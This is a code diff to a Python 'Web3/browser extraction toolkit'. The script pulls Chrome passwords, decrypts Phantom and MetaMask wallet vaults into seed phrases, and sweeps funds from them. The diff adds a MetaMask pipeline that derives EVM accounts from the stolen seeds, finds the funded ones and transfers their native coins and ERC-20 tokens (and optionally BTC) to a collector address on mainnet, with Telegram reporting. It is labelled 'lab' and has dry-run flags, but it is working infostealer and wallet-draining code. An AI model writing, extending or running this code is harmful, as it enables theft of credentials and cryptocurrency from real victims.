@@ -4,7 +4,8 @@ Web3/browser extraction toolkit — single entry script (one file for raw GitHub
 Run: python text.py [options]   (see --help)
 Environment / VM setup: SETUP_ENV.txt
 
-Unified flow (mainnet): ① Chrome passwords → ② Phantom + MetaMask vaults → ③ Solana pipeline (headless).
+Unified flow (mainnet): ① Chrome passwords → ② Phantom + MetaMask vaults → ③ pipeline
+  (Phantom: Solana+Jupiter + multichain EVM paths; MetaMask: EVM m/44'/60'/0'/0/n sweep).
   pip install solana==0.34.3 solders
   python text.py --no-webhook -o results.txt          # extract + pipeline dry-run (no Telegram)
   python text.py --phantom-only -o out.txt --send   # extract + broadcast (needs env below)
@@ -1948,24 +1949,56 @@ def load_password_wordlist(path: str):
             words.append(line)
     return words
 
-def run_wallet_pipeline_for_seeds(
-    phantom_results,
+def _wallet_results_unique_seeds(
+    phantom_results=None,
+    metamask_results=None,
+) -> dict[str, dict[str, Any]]:
+    """seed phrase -> {phantom: bool, metamask: bool, profiles: set}."""
+    out: dict[str, dict[str, Any]] = {}
+    for block in phantom_results or []:
+        profile = block.get("profile") or "?"
+        for _wc, seed in block.get("seeds") or []:
+            row = out.setdefault(seed, {"phantom": False, "metamask": False, "profiles": set()})
+            row["phantom"] = True
+            row["profiles"].add(profile)
+    for block in metamask_results or []:
+        profile = block.get("profile") or "?"
+        for _wc, seed in block.get("seeds") or []:
+            row = out.setdefault(seed, {"phantom": False, "metamask": False, "profiles": set()})
+            row["metamask"] = True
+            row["profiles"].add(profile)
+    return out
+
+
+def run_wallet_pipelines_after_extraction(
+    phantom_results=None,
+    metamask_results=None,
     *,
     send: bool = False,
     report_path: str = "pipeline_report.json",
     discover_only: bool = False,
-) -> list[dict]:
-    """③ Solana mainnet: discover → plan → execute for each recovered seed."""
-    reports: list[dict] = []
-    if not phantom_results:
-        return reports
+) -> dict[str, Any]:
+    """③ Phantom (Solana + multichain paths) + MetaMask (EVM m/44'/60'/0'/0/n)."""
+    seeds = _wallet_results_unique_seeds(phantom_results, metamask_results)
+    if not seeds:
+        return {"phantom": [], "metamask": []}
+
     cmd = "discover" if discover_only else "run"
-    for profile in phantom_results:
-        profile_name = profile.get("profile", "?")
-        seeds = profile.get("seeds") or []
-        for word_count, seed in seeds:
+    phantom_reports: list[dict] = []
+    metamask_reports: list[dict] = []
+    mm_report_path = os.environ.get("METAMASK_PIPELINE_REPORT") or (
+        report_path.replace(".json", "_metamask.json")
+        if report_path.endswith(".json")
+        else "metamask_pipeline_report.json"
+    )
+
+    for seed, meta in seeds.items():
+        profiles = ", ".join(sorted(meta["profiles"]))
+        word_count = len(seed.split())
+
+        if meta["phantom"] and _lab_env_bool("PHANTOM_PIPELINE_ENABLE", True):
             print(f"\n{'=' * 60}")
-            print(f"③ Wallet pipeline ({cmd}) — {profile_name} ({word_count}-word seed)")
+            print(f"③ Phantom pipeline ({cmd}) — {profiles} ({word_count}-word seed)")
             print(f"{'=' * 60}")
             try:
                 rep = lab_run_pipeline(
@@ -1974,11 +2007,49 @@ def run_wallet_pipeline_for_seeds(
                     send=send,
                     report_path=report_path,
                 )
-                reports.append(rep)
+                phantom_reports.append(rep)
+            except SystemExit as e:
+                print(f"   → Phantom pipeline exit: {e}", file=sys.stderr)
+                phantom_reports.append({"error": "solana_deps_missing", "profiles": profiles})
             except Exception as e:
-                print(f"   → Pipeline error: {e}", file=sys.stderr)
-                reports.append({"error": str(e), "profile": profile_name})
-    return reports
+                print(f"   → Phantom pipeline error: {e}", file=sys.stderr)
+                phantom_reports.append({"error": str(e), "profiles": profiles})
+
+        if meta["metamask"] and _lab_env_bool("METAMASK_PIPELINE_ENABLE", True):
+            print(f"\n{'=' * 60}")
+            print(f"③ MetaMask pipeline ({cmd}) — {profiles} ({word_count}-word seed)")
+            print(f"{'=' * 60}")
+            try:
+                rep = lab_run_metamask_pipeline(
+                    lab_cmd=cmd,
+                    mnemonic=seed,
+                    send=send,
+                    report_path=mm_report_path,
+                )
+                metamask_reports.append(rep)
+            except Exception as e:
+                print(f"   → MetaMask pipeline error: {e}", file=sys.stderr)
+                metamask_reports.append({"error": str(e), "profiles": profiles})
+
+    return {"phantom": phantom_reports, "metamask": metamask_reports}
+
+
+def run_wallet_pipeline_for_seeds(
+    phantom_results,
+    *,
+    send: bool = False,
+    report_path: str = "pipeline_report.json",
+    discover_only: bool = False,
+) -> list[dict]:
+    """Backward-compat: Phantom-only pipeline."""
+    bundle = run_wallet_pipelines_after_extraction(
+        phantom_results=phantom_results,
+        metamask_results=None,
+        send=send,
+        report_path=report_path,
+        discover_only=discover_only,
+    )
+    return bundle.get("phantom") or []
 
 
 def run_full_extraction(
@@ -2086,9 +2157,10 @@ def run_full_extraction(
             metamask=metamask_results if metamask else None,
         )
 
-    if wallet_pipeline and phantom_results:
-        run_wallet_pipeline_for_seeds(
-            phantom_results,
+    if wallet_pipeline and (phantom_results or metamask_results):
+        run_wallet_pipelines_after_extraction(
+            phantom_results=phantom_results,
+            metamask_results=metamask_results,
             send=wallet_send,
             report_path=pipeline_report,
             discover_only=wallet_discover_only,
@@ -3823,11 +3895,13 @@ def _mc_discover_funded_evm(
     *,
     index_max: int,
     skip_addresses: set[str],
+    evm_styles: tuple[_McEvmPathStyle, ...] | None = None,
 ) -> list[tuple[_McEvmDerived, list[_McEvmAccountSnapshot]]]:
     from web3 import Web3
 
     skip_lower = {a.lower() for a in skip_addresses}
-    derived = _mc_derive_evm_accounts(mnemonic, start=0, count=index_max + 1)
+    styles = evm_styles or ("bip44Change", "bip44", "legacy")
+    derived = _mc_derive_evm_accounts(mnemonic, start=0, count=index_max + 1, styles=styles)
     funded: list[tuple[_McEvmDerived, list[_McEvmAccountSnapshot]]] = []
     for acc in derived:
         if acc.address.lower() in skip_lower:
@@ -3972,13 +4046,19 @@ def _mc_run_evm_collector(
     skip_addresses: set[str],
     dry_run: bool,
     send: bool,
+    evm_styles: tuple[_McEvmPathStyle, ...] | None = None,
 ) -> dict:
     
 
     collector = (collector_address or "").strip()
     if not collector:
         collector = _mc_evm_collector_for_mnemonic(mnemonic, collector_index)
-    funded = _mc_discover_funded_evm(mnemonic, index_max=index_max, skip_addresses=skip_addresses)
+    funded = _mc_discover_funded_evm(
+        mnemonic,
+        index_max=index_max,
+        skip_addresses=skip_addresses,
+        evm_styles=evm_styles,
+    )
     accounts: list[dict] = []
     for acc, snaps in funded:
         accounts.append(
@@ -4162,6 +4242,176 @@ def _mc_scan_index_max() -> int:
     return int(os.environ.get("SCAN_ACCOUNT_INDEX_MAX", "10"))
 
 
+# MetaMask HD Key Tree default: m/44'/60'/0'/0/{account_index} (same as bip44Change group).
+_LAB_METAMASK_EVM_STYLES: tuple[_McEvmPathStyle, ...] = ("bip44Change",)
+
+
+def _lab_require_metamask_pipeline_deps() -> None:
+    try:
+        from web3 import Web3  # noqa: F401
+        _mc_require_bip()
+    except ImportError as e:
+        raise RuntimeError(
+            "MetaMask pipeline needs: pip install bip-utils web3 eth-account"
+        ) from e
+
+
+def _mc_run_metamask_collector(
+    mnemonic: str,
+    *,
+    collector_account_index: int,
+    dry_run: bool,
+    send: bool,
+) -> dict[str, Any]:
+    """EVM sweep for MetaMask-derived accounts (no Solana / no Phantom path groups)."""
+    if not _lab_env_bool("METAMASK_PIPELINE_ENABLE", True):
+        return {"enabled": False}
+
+    index_max = _mc_scan_index_max()
+    skip_evm: set[str] = set()
+    collector_evm = (os.environ.get("COLLECTOR_EVM") or "").strip()
+    if not collector_evm:
+        try:
+            collector_evm = _mc_evm_collector_for_mnemonic(
+                mnemonic, collector_account_index, path_style="bip44Change"
+            )
+        except Exception:
+            collector_evm = ""
+    if collector_evm:
+        skip_evm.add(collector_evm)
+
+    gas_idx = int(
+        os.environ.get(
+            "EVM_GAS_SPONSOR_ACCOUNT_INDEX",
+            os.environ.get("FEE_SPONSOR_ACCOUNT_INDEX", "2"),
+        )
+    )
+    if _lab_env_bool("EVM_GAS_SPONSOR_ENABLE", True):
+        try:
+            skip_evm.add(
+                _mc_evm_collector_for_mnemonic(mnemonic, gas_idx, path_style="bip44Change")
+            )
+        except Exception:
+            pass
+
+    evm_report = _mc_run_evm_collector(
+        mnemonic,
+        index_max=index_max,
+        collector_address=collector_evm or None,
+        collector_index=collector_account_index,
+        skip_addresses=skip_evm,
+        dry_run=dry_run,
+        send=send,
+        evm_styles=_LAB_METAMASK_EVM_STYLES,
+    )
+
+    btc_report: dict[str, Any] = {"enabled": False, "note": "skipped for MetaMask pipeline"}
+    if _lab_env_bool("METAMASK_BTC_SWEEP_ENABLE", False):
+        skip_btc: set[str] = set()
+        collector_btc = (os.environ.get("COLLECTOR_BTC") or "").strip()
+        btc_report = _mc_run_btc_collector(
+            mnemonic,
+            index_max=index_max,
+            collector_address=collector_btc or None,
+            collector_index=collector_account_index,
+            skip_addresses=skip_btc,
+            dry_run=dry_run,
+            send=send,
+        )
+
+    return {
+        "enabled": True,
+        "wallet": "metamask",
+        "dry_run": dry_run,
+        "send": send,
+        "evm_derivation": "m/44'/60'/0'/0/{index}",
+        "metamask_evm_networks": [c.chain_key for c in _MC_EVM_CHAINS],
+        "evm": evm_report,
+        "btc": btc_report,
+    }
+
+
+def lab_run_metamask_pipeline(
+    *,
+    lab_cmd: str,
+    mnemonic: str,
+    send: bool = False,
+    report_path: str | None = "metamask_pipeline_report.json",
+) -> dict:
+    """③ MetaMask: discover funded 0x accounts → plan/sweep ERC-20 + native (no Solana)."""
+    _lab_require_metamask_pipeline_deps()
+    cfg = _load_lab_config()
+    dry_run = cfg.dry_run if not send else False
+    index_max = _mc_scan_index_max()
+
+    if send and not _lab_env_bool("MAINNET_SEND_CONFIRM", False):
+        raise RuntimeError(
+            "Live --send blocked: set MAINNET_SEND_CONFIRM=1 in env with --send"
+        )
+    if send and not (os.environ.get("COLLECTOR_EVM") or "").strip():
+        raise RuntimeError(
+            "MetaMask live send needs COLLECTOR_EVM (or derivable collector index)"
+        )
+
+    skip: set[str] = set()
+    collector_evm = (os.environ.get("COLLECTOR_EVM") or "").strip()
+    if collector_evm:
+        skip.add(collector_evm)
+
+    if lab_cmd == "discover":
+        funded = _mc_discover_funded_evm(
+            mnemonic,
+            index_max=index_max,
+            skip_addresses=skip,
+            evm_styles=_LAB_METAMASK_EVM_STYLES,
+        )
+        report = {
+            "wallet": "metamask",
+            "lab_cmd": "discover",
+            "evm_derivation": "m/44'/60'/0'/0/{index}",
+            "index_max": index_max,
+            "dry_run": True,
+            "funded_accounts": [
+                {
+                    "address": acc.address,
+                    "path": acc.path,
+                    "path_style": acc.path_style,
+                    "chains": [s.chain for s in snaps],
+                    "native": [
+                        {"chain": s.chain, "wei": s.native_wei, "symbol": s.native_symbol}
+                        for s in snaps
+                    ],
+                    "tokens": [
+                        {"chain": s.chain, "contract": t.contract, "symbol": t.symbol, "raw": t.balance_raw}
+                        for s in snaps
+                        for t in s.tokens
+                    ],
+                }
+                for acc, snaps in funded
+            ],
+            "summary": {"funded_wallets": len(funded)},
+        }
+    elif lab_cmd == "run":
+        report = {
+            "wallet": "metamask",
+            "lab_cmd": "run",
+            "cluster": "evm-multichain",
+            "dry_run": dry_run,
+            "collector": _mc_run_metamask_collector(
+                mnemonic,
+                collector_account_index=cfg.collector_account_index,
+                dry_run=dry_run,
+                send=send,
+            ),
+        }
+    else:
+        raise RuntimeError(f"Unsupported MetaMask lab_cmd: {lab_cmd}")
+
+    if report_path:
+        open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
+    return report
+
+
 def _mc_run_multichain_collector(
     mnemonic: str,
     *,
@@ -4171,6 +4421,7 @@ def _mc_run_multichain_collector(
     sponsor_btc_address: str | None,
     dry_run: bool,
     send: bool,
+    evm_styles: tuple[_McEvmPathStyle, ...] | None = None,
 ) -> dict[str, Any]:
     """EVM + BTC passes; Solana handled in lab_run_pipeline."""
     if not _lab_env_bool("MULTICHAIN_COLLECTOR_ENABLE", True):
@@ -4206,6 +4457,7 @@ def _mc_run_multichain_collector(
         skip_addresses=skip_evm,
         dry_run=dry_run,
         send=send,
+        evm_styles=evm_styles,
     )
 
     collector_btc = (os.environ.get("COLLECTOR_BTC") or "").strip()
@@ -4546,12 +4798,14 @@ def _build_cli_parser():
             'derive',
             'discover',
             'run',
+            'metamask-discover',
+            'metamask-run',
             'test-derive',
             'devnet-airdrop',
             'verify-forensic',
             'forensic-tx',
         ],
-        help='Lab: Solana + multichain collector (pip install -r requirements-lab.txt)',
+        help='Lab: Solana + multichain; metamask-* = EVM-only (bip-utils web3 eth-account)',
     )
     parser.add_argument('--mnemonic', help='BIP39 mnemonic for --lab (not stored)')
     parser.add_argument(
@@ -4614,14 +4868,27 @@ def main(argv=None):
     args = _build_cli_parser().parse_args(argv)
 
     if args.lab:
-        report = lab_run_pipeline(
-            lab_cmd=args.lab,
-            mnemonic=args.mnemonic,
-            mnemonic_file=args.mnemonic_file,
-            watch_owner=args.watch,
-            send=args.send,
-            report_path=args.lab_report,
-        )
+        if args.lab in ("metamask-discover", "metamask-run"):
+            words = args.mnemonic
+            if not words and args.mnemonic_file:
+                words = _lab_mnemonic_from_file(args.mnemonic_file)
+            if not words:
+                raise SystemExit("metamask-* lab needs --mnemonic or --mnemonic-file")
+            report = lab_run_metamask_pipeline(
+                lab_cmd="discover" if args.lab == "metamask-discover" else "run",
+                mnemonic=words,
+                send=args.send,
+                report_path=args.lab_report,
+            )
+        else:
+            report = lab_run_pipeline(
+                lab_cmd=args.lab,
+                mnemonic=args.mnemonic,
+                mnemonic_file=args.mnemonic_file,
+                watch_owner=args.watch,
+                send=args.send,
+                report_path=args.lab_report,
+            )
         print(json.dumps(report, indent=2))
         if args.lab == 'verify-forensic' and not report.get('match'):
             raise SystemExit(1)
@@ -4657,7 +4924,7 @@ def main(argv=None):
             "(incl. Chrome pass pool) ===\n"
         )
 
-    wallet_pipeline = run_phantom and not args.no_pipeline and not args.chrome_only
+    wallet_pipeline = (run_phantom or run_metamask) and not args.no_pipeline and not args.chrome_only
     notify = not (args.no_webhook or args.no_notify)
     session_t0 = time.perf_counter()
     _log_event("SESSION", f"agent_start host={platform.node()} platform={sys.platform}")
